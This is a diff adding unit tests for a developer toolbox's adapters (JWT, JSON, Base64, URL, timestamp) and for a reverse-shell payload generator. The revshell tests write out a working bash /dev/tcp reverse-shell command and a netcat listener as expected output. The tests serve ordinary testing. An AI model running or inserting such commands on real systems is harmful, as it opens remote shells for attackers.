@@ -1,0 +1,89 @@
+import { describe, expect, it } from 'vitest'
+import { ADAPTERS } from '../adapters.js'
+import { parseBlockBody, serializeBlock } from '../blockFormat.js'
+import { formatJSON } from '../../utils/jwtDecoder.js'
+import { listenerCommands, reverseShellPayloads } from '../../utils/reverseShellGenerator.js'
+
+const b64url = (obj) => btoa(JSON.stringify(obj)).replace(/=+$/, '').replace(/\+/g, '-').replace(/\//g, '_')
+const header = { alg: 'HS256', typ: 'JWT' }
+const payload = { sub: '1' }
+const TOKEN = `${b64url(header)}.${b64url(payload)}.sig`
+
+describe('pilot adapters', () => {
+  it('every adapter matches its slug and has defaults for every field', () => {
+    expect(Object.keys(ADAPTERS).sort()).toEqual(['base64', 'json', 'jwt', 'revshell', 'timestamp', 'url'])
+    for (const [slug, adapter] of Object.entries(ADAPTERS)) {
+      expect(adapter.slug).toBe(slug)
+      for (const field of adapter.fields) {
+        expect(typeof adapter.defaults[field.name]).toBe('string')
+        if (field.kind === 'select') expect(field.options).toContain(adapter.defaults[field.name])
+      }
+      expect(() => adapter.run(adapter.defaults)).not.toThrow()
+      expect(adapter.run(adapter.defaults)).toEqual({ output: '' })
+    }
+  })
+
+  it('jwt decodes header and payload', () => {
+    expect(ADAPTERS.jwt.run({ token: TOKEN })).toEqual({
+      output: `Header\n${formatJSON(header)}\n\nPayload\n${formatJSON(payload)}`,
+    })
+    expect(ADAPTERS.jwt.run({ token: 'a.b' }).error).toContain('Expected 3 parts')
+    expect(ADAPTERS.jwt.run({ token: '' })).toEqual({ output: '' })
+  })
+
+  it('json formats and minifies', () => {
+    expect(ADAPTERS.json.run({ text: '{"a":1}', mode: 'format' })).toEqual({ output: '{\n  "a": 1\n}' })
+    expect(ADAPTERS.json.run({ text: '{\n "a": 1\n}', mode: 'minify' })).toEqual({ output: '{"a":1}' })
+    expect(ADAPTERS.json.run({ text: '{', mode: 'format' }).error).toBeTruthy()
+    expect(ADAPTERS.json.run({ text: '{', mode: 'minify' }).error).toBeTruthy()
+  })
+
+  it('base64 round-trips UTF-8', () => {
+    expect(ADAPTERS.base64.run({ text: 'héllo', mode: 'encode' })).toEqual({ output: 'aMOpbGxv' })
+    expect(ADAPTERS.base64.run({ text: 'aMOpbGxv', mode: 'decode' })).toEqual({ output: 'héllo' })
+    expect(ADAPTERS.base64.run({ text: '%', mode: 'decode' })).toEqual({ error: 'Invalid Base64 input' })
+    expect(ADAPTERS.base64.run({ text: '/w==', mode: 'decode' })).toEqual({ error: 'Invalid Base64 input' })
+  })
+
+  it('url encodes and decodes', () => {
+    expect(ADAPTERS.url.run({ text: 'a b&c', mode: 'encode' })).toEqual({ output: 'a%20b%26c' })
+    expect(ADAPTERS.url.run({ text: 'a%20b%26c', mode: 'decode' })).toEqual({ output: 'a b&c' })
+    expect(ADAPTERS.url.run({ text: '%E0%A4%A', mode: 'decode' })).toEqual({ error: 'Invalid URL encoding' })
+  })
+
+  it('timestamp prints the ISO and UTC lines', () => {
+    expect(ADAPTERS.timestamp.run({ value: '1700000000' })).toEqual({
+      output: '2023-11-14T22:13:20.000Z\nTue, 14 Nov 2023 22:13:20 GMT',
+    })
+    expect(ADAPTERS.timestamp.run({ value: 'abc' }).error).toBeTruthy()
+  })
+
+  describe('revshell', () => {
+    const input = { payload: 'Bash TCP (simple)', lhost: '10.0.0.5', lport: '4444', listener: 'netcat' }
+
+    it('fills the payload and the listener', () => {
+      expect(ADAPTERS.revshell.run(input)).toEqual({
+        output: 'bash -i >& /dev/tcp/10.0.0.5/4444 0>&1\n\nListener\nnc -lvnp 4444',
+      })
+      expect(ADAPTERS.revshell.run({ ...input, payload: 'nope' }).error).toBeTruthy()
+    })
+
+    it('offers every payload and listener in catalog order', () => {
+      const [payloadField, , , listenerField] = ADAPTERS.revshell.fields
+      const names = Object.values(reverseShellPayloads).flatMap((c) => c.payloads.map((p) => p.name))
+      expect(payloadField.kind).toBe('select')
+      expect(payloadField.options).toEqual(names)
+      expect(listenerField.kind).toBe('select')
+      expect(listenerField.options).toEqual(Object.keys(listenerCommands))
+    })
+
+    it('socat output survives a block round trip', () => {
+      const full = { ...input, listener: 'socat' }
+      const { output } = ADAPTERS.revshell.run(full)
+      expect(output).toContain('`tty`')
+      const lines = serializeBlock('revshell', { input: full, output }).split('\n')
+      const parsed = parseBlockBody(lines.slice(1, -1).join('\n'))
+      expect(parsed).toEqual({ ok: true, input: full, output })
+    })
+  })
+})
